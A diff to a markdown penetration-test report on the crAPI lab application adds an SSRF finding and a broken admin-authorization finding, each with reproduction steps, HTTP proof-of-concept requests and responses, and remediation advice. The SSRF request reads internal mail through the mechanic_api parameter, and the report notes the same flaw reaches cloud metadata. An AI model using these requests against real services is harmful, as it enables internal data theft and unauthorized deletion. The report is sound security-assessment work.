@@ -35,7 +35,7 @@
     </tr>
     <tr>
       <td><strong>Report Status</strong></td>
-      <td>Authenticated API Testing In Progress · 2 High, 1 Medium &amp; 1 Informational Findings Confirmed</td>
+      <td>Authenticated API Testing In Progress · 1 Critical, 3 High, 1 Medium &amp; 2 Informational Findings Confirmed</td>
     </tr>
     <tr>
       <td><strong>Evidence Repository</strong></td>
@@ -62,7 +62,7 @@
 
 A formal grey-box Vulnerability Assessment and Penetration Testing (VAPT) engagement is being conducted against the **Connected-Car Web & REST API Platform (crAPI)**. The objective of this assessment is to evaluate the security posture of the platform's public-facing web gateway, backend microservice routing layer, authentication and authorization controls, and supporting REST API endpoints against industry-recognized threat models.
 
-Initial network discovery, service fingerprinting, and unauthenticated API endpoint enumeration have been completed against the target host, and authenticated API security testing is actively underway. To date, **2 High-severity vulnerabilities** (`CRAPI-002`: Broken Object Level Authorization in Vehicle Location API; `CRAPI-003`: Mass Assignment / Order Status Manipulation in Shop Orders API), **1 Medium-severity vulnerability** (`CRAPI-001`: Excessive Data Exposure via Community Posts API), and **1 Informational observation** (`INFO-001`: 7-day unrevokable RS256 JWT lifetime) have been confirmed and documented alongside the verified attack surface and baseline controls.
+Initial network discovery, service fingerprinting, and unauthenticated API endpoint enumeration have been completed against the target host, and authenticated API security testing is actively underway. To date, **1 Critical-severity vulnerability** (`CRAPI-004`: Full-Read Server-Side Request Forgery in Mechanic Contact API), **3 High-severity vulnerabilities** (`CRAPI-002`: Broken Object Level Authorization in Vehicle Location API; `CRAPI-003`: Mass Assignment / Order Status Manipulation in Shop Orders API; `CRAPI-005`: Broken Function Level Authorization on Admin Video Deletion Endpoint), **1 Medium-severity vulnerability** (`CRAPI-001`: Excessive Data Exposure via Community Posts API), and **2 Informational observations** (`INFO-001`: 7-day unrevokable RS256 JWT lifetime; `INFO-002`: wildcard `access-control-allow-origin: *` CORS header) have been confirmed and documented alongside the verified attack surface and baseline controls.
 
 ### 1.2 Overall Risk Posture (Summary Matrix)
 
@@ -81,14 +81,14 @@ Initial network discovery, service fingerprinting, and unauthenticated API endpo
     <tr>
       <td><strong>Critical</strong></td>
       <td><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /></td>
-      <td align="center"><code>0</code></td>
-      <td>Pending Additional Testing</td>
+      <td align="center"><code>1</code></td>
+      <td>Confirmed (<code>CRAPI-004</code>)</td>
     </tr>
     <tr>
       <td><strong>High</strong></td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
-      <td align="center"><code>2</code></td>
-      <td>Confirmed (<code>CRAPI-002</code>, <code>CRAPI-003</code>)</td>
+      <td align="center"><code>3</code></td>
+      <td>Confirmed (<code>CRAPI-002</code>, <code>CRAPI-003</code>, <code>CRAPI-005</code>)</td>
     </tr>
     <tr>
       <td><strong>Medium</strong></td>
@@ -105,14 +105,14 @@ Initial network discovery, service fingerprinting, and unauthenticated API endpo
     <tr>
       <td><strong>Informational</strong></td>
       <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
-      <td align="center"><code>1</code></td>
-      <td>Observed (7-Day Unrevokable RS256 JWT Lifetime)</td>
+      <td align="center"><code>2</code></td>
+      <td>Observed (7-Day Unrevokable RS256 JWT Lifetime; Wildcard <code>access-control-allow-origin: *</code> CORS Header)</td>
     </tr>
   </tbody>
   <tfoot>
     <tr>
       <td colspan="2"><strong>Overall Engagement Risk Rating</strong></td>
-      <td colspan="2"><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /> <img src="https://img.shields.io/badge/ASSESSMENT%20IN%20PROGRESS-374151?style=flat-square" alt="ASSESSMENT IN PROGRESS" /></td>
+      <td colspan="2"><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /> <img src="https://img.shields.io/badge/ASSESSMENT%20IN%20PROGRESS-374151?style=flat-square" alt="ASSESSMENT IN PROGRESS" /></td>
     </tr>
   </tfoot>
 </table>
@@ -333,6 +333,14 @@ ffuf -u http://localhost:8888/community/api/FUZZ -w wordlists/api-words.txt -mc 
   </thead>
   <tbody>
     <tr>
+      <td><code>CRAPI-004</code></td>
+      <td><a href="#crapi-004-full-read-server-side-request-forgery-ssrf-in-mechanic-contact-api">Full-Read Server-Side Request Forgery (SSRF) in Mechanic Contact API</a></td>
+      <td><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /></td>
+      <td><code>API7:2023 / CWE-918</code></td>
+      <td><code>POST /workshop/api/merchant/contact_mechanic</code></td>
+      <td>Confirmed</td>
+    </tr>
+    <tr>
       <td><code>CRAPI-002</code></td>
       <td><a href="#crapi-002-broken-object-level-authorization-bola--idor-in-vehicle-location-api">Broken Object Level Authorization (BOLA / IDOR) in Vehicle Location API</a></td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
@@ -349,6 +357,14 @@ ffuf -u http://localhost:8888/community/api/FUZZ -w wordlists/api-words.txt -mc 
       <td>Confirmed</td>
     </tr>
     <tr>
+      <td><code>CRAPI-005</code></td>
+      <td><a href="#crapi-005-broken-function-level-authorization-bfla-on-admin-video-deletion-endpoint">Broken Function Level Authorization (BFLA) on Admin Video Deletion Endpoint</a></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>API5:2023 / CWE-285</code></td>
+      <td><code>DELETE /identity/api/v2/admin/videos/{videoId}</code></td>
+      <td>Confirmed</td>
+    </tr>
+    <tr>
       <td><code>CRAPI-001</code></td>
       <td><a href="#crapi-001-excessive-data-exposure-via-community-posts-api">Excessive Data Exposure via Community Posts API</a></td>
       <td><img src="https://img.shields.io/badge/MEDIUM-D97706?style=flat-square" alt="MEDIUM" /></td>
@@ -362,6 +378,14 @@ ffuf -u http://localhost:8888/community/api/FUZZ -w wordlists/api-words.txt -mc 
       <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
       <td><code>API2:2023 / CWE-613</code></td>
       <td>Identity Token Issuance (<code>/identity/api/auth/*</code>)</td>
+      <td>Observed</td>
+    </tr>
+    <tr>
+      <td><code>INFO-002</code></td>
+      <td><a href="#info-002-permissive-wildcard-cors-policy-on-workshop-api-endpoints">Permissive Wildcard CORS Policy on Workshop API Endpoints</a></td>
+      <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
+      <td><code>API8:2023 / CWE-942</code></td>
+      <td><code>/workshop/api/*</code> (<code>access-control-allow-origin: *</code>)</td>
       <td>Observed</td>
     </tr>
   </tbody>
@@ -652,6 +676,186 @@ Content-Length: 298
 
 <div align="left">
 
+#### `[CRAPI-004]` Full-Read Server-Side Request Forgery (SSRF) in Mechanic Contact API
+
+<table>
+  <tbody>
+    <tr>
+      <td><strong>Severity</strong></td>
+      <td><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /></td>
+      <td><strong>CVSS v3.1 Score</strong></td>
+      <td><code>8.6 (AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N)</code></td>
+    </tr>
+    <tr>
+      <td><strong>OWASP Mapping</strong></td>
+      <td><code>OWASP API7:2023 — Server Side Request Forgery</code></td>
+      <td><strong>MITRE CWE</strong></td>
+      <td><code>CWE-918 (Server-Side Request Forgery)</code></td>
+    </tr>
+    <tr>
+      <td><strong>Affected Component</strong></td>
+      <td><code>crapi-workshop</code> (proxied via <code>crapi-web</code>)</td>
+      <td><strong>Affected Endpoint</strong></td>
+      <td><code>POST /workshop/api/merchant/contact_mechanic</code> (<code>mechanic_api</code> parameter)</td>
+    </tr>
+  </tbody>
+</table>
+
+</div>
+
+- **Description**: The mechanic contact endpoint accepts an arbitrary client-supplied URL in the `mechanic_api` JSON parameter, performs a server-side HTTP request to that target from within the internal container network, and reflects the complete HTTP response body back to the caller inside the `response_from_mechanic_api` JSON property. No URL allowlist, scheme restriction, or private/internal network egress block is enforced.
+- **Business & Security Impact**: By targeting the internal Docker service hostname `http://mailhog:8025/api/v2/messages`, an authenticated attacker reads internal MailHog email queues across the isolated container network—exposing internal container hostnames (`ff58c60e484b`, `mailhog.example`), sender/recipient email addresses, and customer onboarding credentials including vehicle VIN (`93ZKH30XYPM59ZLW7`) and 4-digit registration Pincode (`0200`). In cloud-hosted environments, full-read SSRF enables direct retrieval of cloud instance metadata endpoints (e.g., `169.254.169.254`) and IAM credentials.
+- **Steps to Reproduce**:
+  1. Authenticate as a standard customer and intercept or craft a `POST /workshop/api/merchant/contact_mechanic` request in Burp Suite Repeater.
+  2. Replace the `mechanic_api` JSON value with an internal service URI (`"http://mailhog:8025/api/v2/messages"`).
+  3. Submit the request and inspect `response_from_mechanic_api` in the `HTTP/1.1 200 OK` response to retrieve internal email contents, container hostnames, VIN, and Pincode values.
+
+<details>
+<summary><strong>Proof of Concept &amp; Evidence:</strong> Burp Suite Repeater SSRF Request/Response &amp; Screenshots (<code>finding-04-ssrf-mailhog-01.png</code>, <code>finding-04-ssrf-mailhog-02.png</code>, <code>finding-04-ssrf-mailhog-03.png</code>)</summary>
+
+**HTTP Request (Burp Suite Repeater — JWT redacted):**
+
+```http
+POST /workshop/api/merchant/contact_mechanic HTTP/1.1
+Host: localhost:8888
+Authorization: Bearer <REDACTED_JWT>
+Content-Type: application/json
+Content-Length: 187
+
+{
+    "mechanic_code":"TRAC_JHN",
+    "problem_details":"hiii",
+    "vin":"93ZKH30XYPM59ZLW7",
+    "mechanic_api":"http://mailhog:8025/api/v2/messages",
+    "repeat_request_if_failed":false,
+    "number_of_repeats":1
+}
+```
+
+**Observed HTTP Response Excerpt (`200 OK` — Full-Read Internal MailHog Response):**
+
+```json
+{
+    "response_from_mechanic_api": {
+        "total": 1,
+        "count": 1,
+        "start": 0,
+        "items": [
+            {
+                "ID": "N7_MqQG7EsBW2pG-VknjrsxcHaUYYYHhGYHx2VOBOjU=@mailhog.example",
+                "From": { "Mailbox": "no-reply", "Domain": "example.com" },
+                "To": [ { "Mailbox": "rahul.bastia00", "Domain": "gmail.com" } ],
+                "Content": {
+                    "Headers": {
+                        "Received": [ "from ff58c60e484b by mailhog.example (MailHog)..." ],
+                        "Subject": [ "Welcome to crAPI" ]
+                    }
+                },
+                "Created": "2026-11-27T03:45:43.133Z",
+                "Raw": {
+                    "Data": "...VIN: 93ZKH30XYPM59ZLW7 ... Pincode: 0200...",
+                    "Helo": "ff58c60e484b"
+                }
+            }
+        ]
+    },
+    "status": 200
+}
+```
+
+<br />
+
+![Burp Suite Repeater SSRF Request and MailHog Header Response](../evidence/02-findings/finding-04-ssrf-mailhog-01.png)
+
+<br />
+
+![Burp Suite Repeater SSRF Internal MailHog Metadata Excerpt](../evidence/02-findings/finding-04-ssrf-mailhog-02.png)
+
+<br />
+
+![Burp Suite Repeater SSRF Exposing Customer VIN and Pincode](../evidence/02-findings/finding-04-ssrf-mailhog-03.png)
+
+</details>
+
+- **Remediation Recommendation**: Remove the client-supplied `mechanic_api` URL parameter and resolve approved mechanic webhook destinations strictly server-side from a trusted database lookup keyed by `mechanic_code`. Where outbound URL resolution is unavoidable, enforce strict scheme (`https://` only) and domain allowlisting, resolve DNS prior to connection to block RFC 1918, loopback, link-local (`169.254.0.0/16`), and internal service hostnames, disable HTTP redirects, and avoid reflecting raw upstream response bodies to clients.
+
+---
+
+<div align="left">
+
+#### `[CRAPI-005]` Broken Function Level Authorization (BFLA) on Admin Video Deletion Endpoint
+
+<table>
+  <tbody>
+    <tr>
+      <td><strong>Severity</strong></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><strong>CVSS v3.1 Score</strong></td>
+      <td><code>7.5 (AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H)</code></td>
+    </tr>
+    <tr>
+      <td><strong>OWASP Mapping</strong></td>
+      <td><code>OWASP API5:2023 — Broken Function Level Authorization</code></td>
+      <td><strong>MITRE CWE</strong></td>
+      <td><code>CWE-285 (Improper Authorization)</code></td>
+    </tr>
+    <tr>
+      <td><strong>Affected Component</strong></td>
+      <td><code>crapi-identity</code> (proxied via <code>crapi-web</code>)</td>
+      <td><strong>Affected Endpoint</strong></td>
+      <td><code>DELETE /identity/api/v2/admin/videos/{videoId}</code></td>
+    </tr>
+  </tbody>
+</table>
+
+</div>
+
+- **Description**: Privileged administrative routes under `/identity/api/v2/admin/` validate only that the caller presents a valid, non-expired JWT Bearer token without verifying administrative privilege claims (`role == "admin"`). Consequently, any authenticated standard customer account (`"role": "user"`) can invoke administrative endpoints directly.
+- **Business & Security Impact**: Sending a `DELETE` request to `/identity/api/v2/admin/videos/1` using a standard customer JWT succeeded with `HTTP/1.1 200` (`"User video deleted successfully."`), allowing unprivileged users to arbitrarily delete other customers' uploaded vehicle inspection/media records and compromise platform data integrity and availability.
+- **Steps to Reproduce**:
+  1. Authenticate as a standard customer account (`"role": "user"`) and capture the Bearer JWT.
+  2. Issue `DELETE /identity/api/v2/admin/videos/1` via Burp Suite Repeater using the standard user's `Authorization: Bearer` header.
+  3. Observe `HTTP/1.1 200` with response body `{"message":"User video deleted successfully.","status":200}`.
+
+<details>
+<summary><strong>Proof of Concept &amp; Evidence:</strong> Burp Suite Repeater Request/Response &amp; Screenshot (<code>finding-05-bfla-admin-video-delete.png</code>)</summary>
+
+**HTTP Request (Burp Suite Repeater — Standard `"role": "user"` JWT redacted):**
+
+```http
+DELETE /identity/api/v2/admin/videos/1 HTTP/1.1
+Host: localhost:8888
+Authorization: Bearer <REDACTED_USER_JWT>
+```
+
+**Observed HTTP Response (`200 OK`):**
+
+```http
+HTTP/1.1 200
+Server: openresty/1.27.1.2
+Date: Fri, 27 Nov 2026 13:45:44 GMT
+Content-Type: application/json
+X-Frame-Options: DENY
+Content-Length: 59
+
+{
+  "message":"User video deleted successfully.",
+  "status":200
+}
+```
+
+<br />
+
+![Burp Suite Repeater BFLA Admin Video Deletion](../evidence/02-findings/finding-05-bfla-admin-video-delete.png)
+
+</details>
+
+- **Remediation Recommendation**: Implement centralized role-based access control (RBAC) authorization middleware across all `/identity/api/v2/admin/*` routes (and corresponding administrative routes in peer microservices) that explicitly requires verified administrative role claims (`role == "admin"`) prior to executing any handler logic, denying non-administrative principals with `HTTP 403 Forbidden`. Add automated authorization integration tests covering all privileged endpoints with standard user tokens.
+
+---
+
+<div align="left">
+
 #### `[INFO-001]` Extended 7-Day Unrevokable RS256 JWT Lifetime
 
 <table>
@@ -681,6 +885,40 @@ Content-Length: 298
 
 - **Observation & Security Impact**: Authenticated RS256 JSON Web Tokens issued by the identity service carry a 7-day validity window without server-side session revocation. If an access token is exfiltrated via XSS, client storage exposure, or local interception, an attacker retains valid API access for up to seven days even after user logout or password reset.
 - **Remediation Recommendation**: Reduce access-token lifetimes (e.g., 15–30 minutes), pair them with rotating refresh tokens, and enforce server-side token revocation / denylist validation on logout and credential changes.
+
+---
+
+<div align="left">
+
+#### `[INFO-002]` Permissive Wildcard CORS Policy on Workshop API Endpoints
+
+<table>
+  <tbody>
+    <tr>
+      <td><strong>Severity</strong></td>
+      <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
+      <td><strong>CVSS v3.1 Score</strong></td>
+      <td><code>N/A (Informational / Hardening Observation)</code></td>
+    </tr>
+    <tr>
+      <td><strong>OWASP Mapping</strong></td>
+      <td><code>OWASP API8:2023 — Security Misconfiguration</code></td>
+      <td><strong>MITRE CWE</strong></td>
+      <td><code>CWE-942 (Permissive Cross-domain Policy with Untrusted Domains)</code></td>
+    </tr>
+    <tr>
+      <td><strong>Affected Component</strong></td>
+      <td><code>crapi-workshop</code> (proxied via <code>crapi-web</code>)</td>
+      <td><strong>Affected Endpoint</strong></td>
+      <td><code>/workshop/api/*</code> (<code>access-control-allow-origin: *</code>)</td>
+    </tr>
+  </tbody>
+</table>
+
+</div>
+
+- **Observation & Security Impact**: Responses from `/workshop/api/*` endpoints (observed on `PUT /workshop/api/shop/orders/11` and `POST /workshop/api/merchant/contact_mechanic`) emit the wildcard header `access-control-allow-origin: *` alongside `Vary: origin, Cookie`. While modern browsers block credentialed cookie-based cross-origin reads with `*`, permissive wildcard CORS expands cross-origin exposure for unauthenticated or bearer-header API interactions and violates strict origin-allowlist hardening.
+- **Remediation Recommendation**: Replace `access-control-allow-origin: *` with an explicit allowlist of trusted first-party frontend origins and validate `Origin` headers strictly against that list.
 
 ### 4.3 Technical Finding Template
 
@@ -761,16 +999,16 @@ Authorization: Bearer <REDACTED_JWT>
       <td><strong>Immediate</strong></td>
       <td><code>0–7 Days</code></td>
       <td><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /></td>
-      <td><code>None Identified</code></td>
-      <td>Hotfix authentication bypasses, critical object-level authorization flaws, and exposed administrative actions.</td>
-      <td>Pending Additional Testing</td>
+      <td><code>CRAPI-004</code></td>
+      <td>Eliminate client-supplied URL resolution in <code>POST /workshop/api/merchant/contact_mechanic</code> via server-side <code>mechanic_code</code> lookup, enforce strict outbound domain allowlists, and block private/internal network ranges.</td>
+      <td>Open — Remediation Pending</td>
     </tr>
     <tr>
       <td><strong>Short-Term</strong></td>
       <td><code>8–30 Days</code></td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
-      <td><code>CRAPI-002</code>, <code>CRAPI-003</code></td>
-      <td>Enforce server-side object ownership checks (<code>vehicle.owner_id == current_user.id</code>) on vehicle telemetry endpoints and strict input DTO allowlisting with server-validated return workflows on shop orders.</td>
+      <td><code>CRAPI-002</code>, <code>CRAPI-003</code>, <code>CRAPI-005</code></td>
+      <td>Enforce server-side object ownership checks (<code>vehicle.owner_id == current_user.id</code>), strict input DTO allowlisting with server-validated order return workflows, and centralized RBAC enforcement (<code>role == "admin"</code>) across all <code>/admin/*</code> routes.</td>
       <td>Open — Remediation Pending</td>
     </tr>
     <tr>
@@ -785,8 +1023,8 @@ Authorization: Bearer <REDACTED_JWT>
       <td><strong>Long-Term</strong></td>
       <td><code>61–90 Days</code></td>
       <td><img src="https://img.shields.io/badge/LOW%20%2F%20INFO-2563EB?style=flat-square" alt="LOW / INFO" /></td>
-      <td><code>INFO-001</code></td>
-      <td>Shorten 7-day RS256 JWT lifetime, implement server-side revocation on logout/password reset, and embed API contract regression checks in CI/CD.</td>
+      <td><code>INFO-001</code>, <code>INFO-002</code></td>
+      <td>Shorten 7-day RS256 JWT lifetime with server-side revocation, replace wildcard CORS (<code>*</code>) with an explicit origin allowlist, and embed API contract/RBAC regression checks in CI/CD.</td>
       <td>Open — Advisory</td>
     </tr>
   </tbody>
@@ -807,6 +1045,14 @@ Authorization: Bearer <REDACTED_JWT>
   </thead>
   <tbody>
     <tr>
+      <td><code>CRAPI-004</code></td>
+      <td>Full-Read Server-Side Request Forgery (SSRF) in Mechanic Contact API</td>
+      <td><img src="https://img.shields.io/badge/CRITICAL-B91C1C?style=flat-square" alt="CRITICAL" /></td>
+      <td><code>0–7 Days</code></td>
+      <td>Resolve mechanic webhook URLs server-side via <code>mechanic_code</code> instead of accepting client-supplied <code>mechanic_api</code> URLs, enforce strict domain allowlisting, and block private/internal IP ranges and hostnames.</td>
+      <td>Open</td>
+    </tr>
+    <tr>
       <td><code>CRAPI-002</code></td>
       <td>Broken Object Level Authorization (BOLA / IDOR) in Vehicle Location API</td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
@@ -823,6 +1069,14 @@ Authorization: Bearer <REDACTED_JWT>
       <td>Open</td>
     </tr>
     <tr>
+      <td><code>CRAPI-005</code></td>
+      <td>Broken Function Level Authorization (BFLA) on Admin Video Deletion Endpoint</td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>8–30 Days</code></td>
+      <td>Implement centralized RBAC middleware across all <code>/identity/api/v2/admin/*</code> routes requiring verified <code>admin</code> role claims prior to executing destructive operations.</td>
+      <td>Open</td>
+    </tr>
+    <tr>
       <td><code>CRAPI-001</code></td>
       <td>Excessive Data Exposure via Community Posts API</td>
       <td><img src="https://img.shields.io/badge/MEDIUM-D97706?style=flat-square" alt="MEDIUM" /></td>
@@ -836,6 +1090,14 @@ Authorization: Bearer <REDACTED_JWT>
       <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
       <td><code>61–90 Days</code></td>
       <td>Reduce RS256 access-token TTL, adopt rotating refresh tokens, and enforce server-side token revocation on logout and credential updates.</td>
+      <td>Open</td>
+    </tr>
+    <tr>
+      <td><code>INFO-002</code></td>
+      <td>Permissive Wildcard CORS Policy on Workshop API Endpoints</td>
+      <td><img src="https://img.shields.io/badge/INFO-4B5563?style=flat-square" alt="INFO" /></td>
+      <td><code>61–90 Days</code></td>
+      <td>Replace <code>access-control-allow-origin: *</code> on <code>/workshop/api/*</code> responses with a strict allowlist of trusted frontend origins.</td>
       <td>Open</td>
     </tr>
   </tbody>
